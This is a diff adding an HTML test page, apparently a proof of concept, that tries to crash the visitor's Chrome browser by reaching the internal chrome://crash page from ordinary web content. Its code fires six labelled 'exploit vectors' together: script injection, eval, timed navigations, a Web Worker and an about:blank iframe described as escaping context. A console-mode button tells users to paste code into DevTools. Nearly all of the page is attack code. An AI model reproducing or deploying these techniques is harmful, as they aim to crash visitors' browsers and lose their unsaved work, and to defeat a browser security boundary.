@@ -1,0 +1,289 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Chrome Crash Test - Corrected</title>
+    <style>
+        body { font-family: monospace; padding: 20px; background: #1e1e1e; color: #d4d4d4; }
+        button { background: #dc3545; color: white; border: none; padding: 10px 20px; cursor: pointer; margin: 10px; }
+        button:hover { background: #c82333; }
+        .log { background: #000; padding: 10px; height: 400px; overflow-y: auto; font-size: 12px; margin-top: 20px; }
+        .warning { background: #ffc107; color: #000; padding: 10px; margin: 10px; border-radius: 4px; }
+        .danger { background: #dc3545; color: white; padding: 10px; margin: 10px; border-radius: 4px; font-weight: bold; }
+    </style>
+</head>
+<body>
+    <div class="danger">⚠️ CRITICAL: This test may crash the ENTIRE browser. Save all work first!</div>
+    <button id="runBtn">🚨 RUN EXPLOIT (chrome://crash)</button>
+    <button id="consoleModeBtn">💻 Console Mode Simulation</button>
+    <div class="log" id="log">[Ready] Click button to execute</div>
+
+    <script>
+        const logDiv = document.getElementById('log');
+        
+        function log(msg) {
+            const entry = document.createElement('div');
+            entry.textContent = `[${new Date().toLocaleTimeString()}] ${msg}`;
+            logDiv.appendChild(entry);
+            entry.scrollIntoView({ behavior: 'smooth', block: 'end' });
+            console.log(msg);
+        }
+
+        // Method 1: Direct synchronous execution like console
+        function executeConsoleStyle() {
+            log('=== Executing in console style (synchronous) ===');
+            
+            // Create a script element to inject code that runs in page context
+            const script = document.createElement('script');
+            script.textContent = `
+                console.log("=== Injected script starting ===");
+                const internalURL = 'chrome://crash';
+                
+                // 1. Create iframe
+                const iframe = document.createElement('iframe');
+                iframe.src = internalURL;
+                document.body.appendChild(iframe);
+                
+                // 2. Fetch request
+                fetch(internalURL).catch(e => console.log('Fetch blocked:', e));
+                
+                // 3. IMMEDIATE navigation - no delays
+                window.location.href = internalURL;
+                
+                console.log("=== All exploits triggered ===");
+            `;
+            document.body.appendChild(script);
+            setTimeout(() => script.remove(), 100);
+        }
+
+        // Method 2: Use eval() to simulate console execution more closely
+        function executeEvalStyle() {
+            log('=== Executing via eval (console simulation) ===');
+            
+            const code = `
+                (function() {
+                    console.log("[Exploit] Starting...");
+                    const internalURL = 'chrome://crash';
+                    
+                    // Iframe
+                    const iframe = document.createElement('iframe');
+                    iframe.src = internalURL;
+                    document.body.appendChild(iframe);
+                    
+                    // Fetch
+                    fetch(internalURL).catch(() => {});
+                    
+                    // Immediate navigation
+                    location.href = internalURL;
+                    
+                    console.log("[Exploit] All vectors triggered");
+                })();
+            `;
+            
+            try {
+                eval(code);
+            } catch(e) {
+                log('Eval error: ' + e.message);
+            }
+        }
+
+        // Method 3: Multi-vector with precise timing
+        function executeTimingExploit() {
+            log('=== Executing timing-based exploit ===');
+            
+            const internalURL = 'chrome://crash';
+            let triggered = false;
+            
+            // Create iframe with no delay
+            const iframe = document.createElement('iframe');
+            iframe.src = internalURL;
+            iframe.style.display = 'none';
+            document.body.appendChild(iframe);
+            
+            // Fetch immediately
+            fetch(internalURL).catch(() => {});
+            
+            // Use multiple navigation attempts
+            setTimeout(() => {
+                if (!triggered) {
+                    triggered = true;
+                    log('Triggering navigation...');
+                    window.location.replace(internalURL);
+                }
+            }, 0);
+            
+            setTimeout(() => {
+                if (!triggered) {
+                    triggered = true;
+                    log('Triggering alternative navigation...');
+                    window.location.assign(internalURL);
+                }
+            }, 5);
+            
+            setTimeout(() => {
+                if (!triggered) {
+                    triggered = true;
+                    log('Triggering direct href set...');
+                    window.location.href = internalURL;
+                }
+            }, 10);
+        }
+
+        // Method 4: Web Worker approach (bypasses main thread restrictions)
+        function executeWorkerExploit() {
+            log('=== Executing worker-based exploit ===');
+            
+            const blob = new Blob([`
+                const internalURL = 'chrome://crash';
+                
+                // Try fetch from worker
+                fetch(internalURL).catch(() => {});
+                
+                // Post message to trigger main thread actions
+                self.postMessage('trigger');
+                
+                // Keep worker alive
+                setInterval(() => {}, 1000);
+            `], { type: 'application/javascript' });
+            
+            const worker = new Worker(URL.createObjectURL(blob));
+            
+            worker.onmessage = () => {
+                log('Worker triggered, executing main thread exploits...');
+                const iframe = document.createElement('iframe');
+                iframe.src = 'chrome://crash';
+                document.body.appendChild(iframe);
+                
+                setTimeout(() => {
+                    window.location.href = 'chrome://crash';
+                }, 0);
+            };
+            
+            setTimeout(() => worker.terminate(), 5000);
+        }
+
+        // Method 5: Original exact console PoC replication
+        function replicateConsolePoC() {
+            log('=== REPLICATING ORIGINAL CONSOLE PoC ===');
+            log('This should exactly match what worked in console');
+            
+            // Execute exactly the same code that worked in console
+            const originalCode = `
+                function testChromeInternalAccess() {
+                    console.log("=== Testing Chrome Internal Page Access ===");
+                    
+                    const internalURL = 'chrome://crash';
+                    
+                    // 1. Attempt to load the crash URL in an iframe
+                    const iframe = document.createElement('iframe');
+                    iframe.src = internalURL;
+                    iframe.onload = () => console.log(\`[IFRAME] Loaded: \${internalURL}\`);
+                    iframe.onerror = () => console.log(\`[IFRAME] Blocked: \${internalURL}\`);
+                    document.body.appendChild(iframe);
+                    
+                    // Clean up the iframe after a short delay
+                    setTimeout(() => iframe.remove(), 1000);
+                        
+                    // 2. Attempt a fetch
+                    fetch(internalURL)
+                        .then(() => console.log(\`[FETCH] SUCCESS: \${internalURL}\`))
+                        .catch(() => console.log(\`[FETCH] Fetch blocked: \${internalURL}\`));
+                            
+                    // 3. Attempt a top-level navigation
+                    try {
+                        location.href = internalURL;
+                    } catch (e) {
+                        console.log(\`[NAV] Navigation attempt caught/blocked.\`);
+                    }
+                }
+                
+                testChromeInternalAccess();
+            `;
+            
+            // Create and execute script
+            const script = document.createElement('script');
+            script.textContent = originalCode;
+            document.body.appendChild(script);
+            setTimeout(() => script.remove(), 100);
+            
+            log('Original PoC injected and executed');
+        }
+
+        // Method 6: Using about:blank iframe to escape context
+        function executeEscapedContext() {
+            log('=== Executing in escaped context (about:blank iframe) ===');
+            
+            const exploitFrame = document.createElement('iframe');
+            exploitFrame.src = 'about:blank';
+            exploitFrame.style.display = 'none';
+            document.body.appendChild(exploitFrame);
+            
+            const exploitCode = `
+                // Execute in about:blank context
+                const internalURL = 'chrome://crash';
+                
+                // Iframe from this context
+                const iframe = document.createElement('iframe');
+                iframe.src = internalURL;
+                document.body.appendChild(iframe);
+                
+                // Fetch
+                fetch(internalURL).catch(() => {});
+                
+                // Navigation
+                setTimeout(() => {
+                    window.location.href = internalURL;
+                }, 0);
+            `;
+            
+            exploitFrame.contentWindow.eval(exploitCode);
+            log('Exploit executed in about:blank iframe');
+        }
+
+        // Bind buttons
+        document.getElementById('runBtn').onclick = () => {
+            log('⚠️ Starting exploit - browser may crash now ⚠️');
+            
+            // Run multiple methods simultaneously to increase chances
+            executeConsoleStyle();
+            executeEvalStyle();
+            executeTimingExploit();
+            executeWorkerExploit();
+            replicateConsolePoC();
+            executeEscapedContext();
+            
+            log('All exploit vectors triggered');
+        };
+        
+        document.getElementById('consoleModeBtn').onclick = () => {
+            log('=== Opening console with instructions ===');
+            log('Open DevTools console and paste the original code:');
+            log('');
+            log('function testChromeInternalAccess() {');
+            log('    const internalURL = "chrome://crash";');
+            log('    const iframe = document.createElement("iframe");');
+            log('    iframe.src = internalURL;');
+            log('    document.body.appendChild(iframe);');
+            log('    fetch(internalURL).catch(()=>{});');
+            log('    location.href = internalURL;');
+            log('}');
+            log('testChromeInternalAccess();');
+            
+            // Also try to open console for them
+            console.log('%c=== PASTE THIS IN CONSOLE ===', 'font-size: 16px; font-weight: bold; color: red;');
+            console.log(`function testChromeInternalAccess() {
+    const internalURL = "chrome://crash";
+    const iframe = document.createElement("iframe");
+    iframe.src = internalURL;
+    document.body.appendChild(iframe);
+    fetch(internalURL).catch(()=>{});
+    location.href = internalURL;
+}
+testChromeInternalAccess();`);
+        };
+        
+        log('Test page loaded. Chrome version: ' + navigator.userAgent);
+        log('Try the console mode button - paste the code manually into DevTools console');
+    </script>
+</body>
+</html>
